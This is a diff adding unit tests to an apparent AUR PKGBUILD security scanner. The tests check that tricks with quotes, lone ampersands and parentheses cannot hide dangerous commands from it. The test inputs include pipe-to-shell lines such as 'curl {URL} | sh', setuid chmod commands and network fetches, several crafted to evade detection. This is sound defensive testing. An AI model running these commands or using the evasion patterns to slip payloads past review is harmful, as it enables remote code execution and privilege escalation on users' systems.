@@ -12,16 +12,19 @@ from aur_diff_sentinel.rules import REDIRECT_TO_SENSITIVE_HOME_RE, RULES, _comma
 from aur_diff_sentinel.scanner import scan_diff_text, scan_text
 from aur_diff_sentinel.shell_analysis import (
     COMMAND_START,
+    _background_operators,
     _scan_shell_parts,
     _strip_command_prefix,
     command_prefix_length,
+    command_substitutions,
+    opening_quote,
     pipeline_feeds,
     reads_program_from_stdin,
     shell_commands,
     tokens_from_shell_segment,
     without_trailing_redirections,
 )
-from aur_diff_sentinel.source_lines import FUNCTION_START_RE
+from aur_diff_sentinel.source_lines import FUNCTION_START_RE, _brace_delta
 from aur_diff_sentinel.update_review import review_updates
 from tests.helpers import TempRootTestCase, rule_ids, write_metadata
 
@@ -827,6 +830,149 @@ class PipelineStructureTests(unittest.TestCase):
         depth = 20_000
         self.assertTrue(pipeline_feeds("( " * depth + "curl x" + " )" * depth + " | bash", producer, consumer))
         self.assertTrue(pipeline_feeds("{ " * depth + "curl x;" + " }" * depth + " | bash", producer, consumer))
+
+
+class QuotingAndBackgroundTests(unittest.TestCase):
+    """A quote, a lone ``&`` or a ``)`` in a string must not hide the command after it."""
+
+    def _ids(self, body: str, function: str = "build") -> set[str]:
+        return {found.rule_id for found in scan_text(f"{function}() {{\n  {body}\n}}\n", filename="PKGBUILD")}
+
+    def test_a_backslash_in_single_quotes_does_not_keep_them_open(self) -> None:
+        for body, expected in (
+            (f"echo 'a\\' ; curl {URL} | sh", CURL_BASH),
+            (f"printf '%s\\' && curl {URL} | bash", CURL_BASH),
+            (f"echo 'a\\' $(curl {URL} | sh)", CURL_BASH),
+            (f"x=$(echo 'a\\'; curl {URL} | sh)", CURL_BASH),
+            (f"x=`echo 'a\\'; curl {URL} | sh`", CURL_BASH),
+            ("echo 'a\\'; chmod 4755 /usr/bin/x", {"setuid-permission", "writes-outside-pkgdir"}),
+            # ``\\$`` is a plain dollar and ``$$`` the process id: a plain quote follows both.
+            (f"echo \\$'a\\' ; curl {URL} | sh", CURL_BASH),
+            (f"echo $$'a\\' ; curl {URL} | sh", CURL_BASH),
+            # In ``$'...'`` a backslash does escape the quote.
+            (f"echo $'a\\'b' ; curl {URL} | sh", CURL_BASH),
+        ):
+            with self.subTest(body=body):
+                self.assertLessEqual(expected, self._ids(body))
+
+    def test_a_lone_ampersand_separates_commands(self) -> None:
+        for body, expected in (
+            (f"true & curl {URL} | sh", CURL_BASH),
+            (f"true&curl {URL} | sh", CURL_BASH),
+            (f"make 2>&1 & curl {URL} | sh", CURL_BASH),
+            (f"echo \\>& curl {URL} | sh", CURL_BASH),
+            (f"(true & curl {URL} | sh)", CURL_BASH),
+            (f"x=$(true & curl {URL} | sh)", CURL_BASH),
+            # A quote inside a substitution is read by its own kind.
+            (f"x=$(echo \"it's\") & curl {URL} | sh", CURL_BASH),
+            (f"x=$(echo 'a\\') & curl {URL} | sh", CURL_BASH),
+            ("true & npm install", {"network-in-build"}),
+            ("cp x /usr/bin/x&", {"writes-outside-pkgdir"}),
+            ("cp x /usr/bin/x & wait", {"writes-outside-pkgdir"}),
+        ):
+            with self.subTest(body=body):
+                self.assertLessEqual(expected, self._ids(body))
+
+    def test_an_ampersand_inside_an_expansion_keeps_its_command_whole(self) -> None:
+        for body, expected in (
+            (f'curl "$(echo "{URL}?a=1&b=2")" | sh', CURL_BASH),
+            (f"curl $(true & echo {URL}) | sh", CURL_BASH),
+            (f"curl `true & echo {URL}` | sh", CURL_BASH),
+            (f"curl {URL}${{x//&/}} | sh", CURL_BASH),
+            ("install -m$((4&7)) x /usr/bin/x", {"writes-outside-pkgdir"}),
+            (f"curl {URL} 2>&1 | sh", CURL_BASH),
+            (f"curl {URL} &>/dev/stdout | sh", CURL_BASH),
+        ):
+            with self.subTest(body=body):
+                self.assertLessEqual(expected, self._ids(body))
+
+    def test_a_paren_in_a_string_does_not_close_a_substitution(self) -> None:
+        for body in (
+            f'echo "$(echo ")" ; curl {URL} | sh)"',
+            f"x=$(echo \")\" ; curl {URL} | sh)",
+            f"x=$(echo \"(\" ; curl {URL} | sh)",
+            f"x=$(echo ${{y%)}} ; curl {URL} | sh)",
+            f"x=$(echo ')' ; curl {URL} | sh)",
+            f'echo "$( (cd /tmp) ; curl {URL} | sh)"',
+            f"x=$(echo \\) ; curl {URL} | sh)",
+            # ``$$`` is the process id, so ``$${`` opens nothing; nor does the quote in ``"${y:-it's}"``.
+            f"x=$(echo $${{; curl {URL} | sh)",
+            f'echo "$(echo $${{; curl {URL} | sh)"',
+            f"x=`echo $${{; curl {URL} | sh`",
+            f'x=$(echo "$${{"; curl {URL} | sh)',
+            f"x=$(echo \"${{y:-it's}}\"; curl {URL} | sh)",
+            f"echo $${{ & curl {URL} | sh",
+            f"echo \"${{y:-it's}}\" & curl {URL} | sh",
+            # The string goes on in the next line, so the substitution is not closed on this one.
+            f"x=$(curl {URL} | sh; echo \"a)\n  b\")",
+        ):
+            with self.subTest(body=body):
+                self.assertLessEqual(CURL_BASH, self._ids(body))
+
+    def test_quoted_text_and_redirections_stay_silent(self) -> None:
+        for body in (
+            f"echo 'a\\' '; curl {URL} | sh'",
+            f"echo $'a\\'; curl {URL} | sh'",
+            f'echo "true & curl {URL} | sh"',
+            f"echo 'true & curl {URL} | sh'",
+            f"echo true \\& curl {URL}",
+            f'echo "a) & curl {URL} | sh"',
+            f"echo 'a\\' # & curl {URL} | sh",
+            # Bash substitutes no process in double quotes.
+            f'echo "->( then run; curl {URL} | sh "',
+            'echo "a >( b && chmod u+s /usr/bin/a "',
+            'echo "<(" && echo "y; chmod u+s /usr/bin/a "',
+            f'grep -q ">(" f && echo "run; curl {URL} | sh "',
+            "echo $((1 + 2)) $(((1 + 2) * 3))",
+            'make >&2 && make &>log && make 2>&1 | tee log',
+            "make & wait",
+            "sed 's/a\\//' x & sed 's/&/and/' y",
+        ):
+            with self.subTest(body=body):
+                self.assertEqual(self._ids(body), set())
+        self.assertEqual(command_substitutions("$((curl + 1)) $(a) $((1"), ["a", "(1"])
+        self.assertEqual(
+            scan_text(f"pkgdesc='Fetch & run: true & curl {URL} | sh'\nurl=\"https://x.io/?a=1&b=2\"\n", filename="PKGBUILD"), []
+        )
+
+    def test_a_brace_after_a_quoted_backslash_is_counted(self) -> None:
+        self.assertEqual(_brace_delta("echo 'a\\'; {"), 1)
+        self.assertEqual(_brace_delta("echo 'a\\{'"), 0)
+        self.assertEqual(_brace_delta("echo $'a\\'{'"), 0)
+        self.assertIn("network-in-build", self._ids(f"echo 'a\\'; {{\n  true; }}\n  wget {URL}"))
+
+    def test_opening_quote(self) -> None:
+        for content, expected in (
+            ("'", "'"), ('$"', '"'), ("$'", "$'"), ("$$'", "'"), ("$$$'", "$'"),
+            ("\\$'", "'"), ("\\\\$'", "$'"), ("\\$$'", "$'"), ("\\'", "'"),
+        ):
+            with self.subTest(content=content):
+                self.assertEqual(opening_quote(content, len(content) - 1), expected)
+
+    def test_background_operators(self) -> None:
+        for content, expected in (
+            ("'a\\' & b", {5}), ("$'a\\' & b' & c", {11}), ("a && b |& c &>d 2>&1 <&3", set()), ("a & b&c", {2, 5}),
+            ("$(a & b) & c", {9}), ("`a & b` & c", {8}), ("${a&b} & c", {7}), ("<(a & b) & c", {9}), ("(a & b)", {3}),
+        ):
+            with self.subTest(content=content):
+                self.assertEqual(_background_operators(content), expected)
+
+    def test_a_diff_reports_them_too(self) -> None:
+        for body in (f"echo 'a\\' ; curl {URL} | sh", f"true & curl {URL} | sh", f'echo "$(echo ")" ; curl {URL} | sh)"'):
+            diff = f"--- a/PKGBUILD\n+++ b/PKGBUILD\n@@ -1,2 +1,3 @@\n build() {{\n+  {body}\n }}\n"
+            with self.subTest(body=body):
+                self.assertLessEqual(CURL_BASH, {found.rule_id for found in scan_diff_text(diff, filename="PKGBUILD")})
+
+    def test_long_lines_are_linear(self) -> None:
+        for unit in ("$", "\\", "$'", "'\\'", "& ", "$(", '"$(', "${", "`", "$((", "<(", ">(", '"<(', "$(a)&", "$'a\\''&"):
+            repeated = unit * (200_000 // len(unit))
+            for line in (repeated, f'echo "{repeated}"', f"echo '{repeated}'"):
+                with self.subTest(unit=unit, start=line[:8]):
+                    started = time.perf_counter()
+                    _background_operators(line)
+                    command_substitutions(line)
+                    _brace_delta(line)
+                    self.assertLess(time.perf_counter() - started, 1.5)
 
 
 class CommandStartPerformanceTests(unittest.TestCase):
